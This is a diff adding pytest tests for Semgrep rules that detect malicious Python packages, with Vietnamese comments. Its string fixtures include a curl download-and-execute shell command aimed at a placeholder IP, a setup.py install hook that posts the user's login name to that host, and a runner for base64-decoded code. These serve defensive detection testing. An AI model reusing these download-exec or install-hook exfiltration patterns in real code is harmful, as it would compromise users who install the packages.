@@ -656,3 +656,71 @@ def test_semgrep_gap_rules(tmp_path):
                                  "setup.py": BENIGN_SETUP})
     out = semgrep_tool.run({"path": str(tmp_path / "ben")})
     assert [r for r in out["rules"] if r["severity"] == "ERROR"] == [], out
+
+
+SHELL_DL_VAR = '''import subprocess
+def go():
+    cmd = "curl -s http://192.0.2.7/x -o x.exe && x.exe"
+    subprocess.Popen(cmd, shell=True)
+'''
+B64_TO_PROC = '''import base64, subprocess, sys
+def start():
+    code = base64.b64decode("cHJpbnQoMSk=").decode()
+    subprocess.Popen([sys.executable, "-c", code])
+'''
+SETUP_NET_HELPER = '''import requests, os
+from setuptools import setup
+from setuptools.command.install import install
+def send():
+    requests.post("http://192.0.2.7/c", data={"u": os.getlogin()})
+class I(install):
+    def run(self):
+        send()
+        install.run(self)
+setup(name="x", cmdclass={"install": I})
+'''
+BENIGN_B64 = '''import base64, json
+def load(s):
+    return json.loads(base64.b64decode(s))
+'''
+BENIGN_SETUP_README = '''from setuptools import setup
+with open("README.md") as f:
+    long = f.read()
+setup(name="z", long_description=long, url="https://example.org")
+'''
+
+
+@pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
+def test_semgrep_gap_rules_round2(tmp_path):
+    write_pkg(tmp_path / "mal", {"a.py": SHELL_DL_VAR, "b.py": B64_TO_PROC, "setup.py": SETUP_NET_HELPER})
+    out = semgrep_tool.run({"path": str(tmp_path / "mal")})
+    assert "error" not in out, out
+    hits = {r["rule"]: {Path(f["file"]).name for f in r.get("findings", [])} for r in out["rules"]}
+    assert "a.py" in hits.get("cmp198-shell-download-exec", set()), hits
+    assert "b.py" in hits.get("cmp198-decoded-exec-flow", set()), hits
+    assert "setup.py" in hits.get("cmp198-setup-network", set()), hits
+    write_pkg(tmp_path / "ben", {"a.py": BENIGN_B64, "setup.py": BENIGN_SETUP_README, "c.py": BENIGN_GIT})
+    out = semgrep_tool.run({"path": str(tmp_path / "ben")})
+    assert [r for r in out["rules"] if r["severity"] == "ERROR"] == [], out
+
+
+BENIGN_URLRETRIEVE_MOVE = '''import os, shutil, tempfile
+from urllib.request import urlretrieve
+def download(url, out):
+    tmp = tempfile.mktemp(".tmp")
+    urlretrieve(url, tmp)
+    shutil.move(tmp, out)
+    os.unlink(tmp) if os.path.exists(tmp) else None
+    return out
+'''
+
+
+@pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
+def test_urlretrieve_rule_ignores_move(tmp_path):
+    """Bản đầu của cmp198-urlretrieve-exec bắt nhầm gói sạch wget-3.2 (urlretrieve rồi shutil.move)."""
+    write_pkg(tmp_path / "ben", {"wget_like.py": BENIGN_URLRETRIEVE_MOVE})
+    out = semgrep_tool.run({"path": str(tmp_path / "ben")})
+    assert not [r for r in out["rules"] if r["rule"] == "cmp198-urlretrieve-exec"], out
+    write_pkg(tmp_path / "mal", {"d.py": URLRETRIEVE_EXEC})
+    out = semgrep_tool.run({"path": str(tmp_path / "mal")})
+    assert [r for r in out["rules"] if r["rule"] == "cmp198-urlretrieve-exec"], out
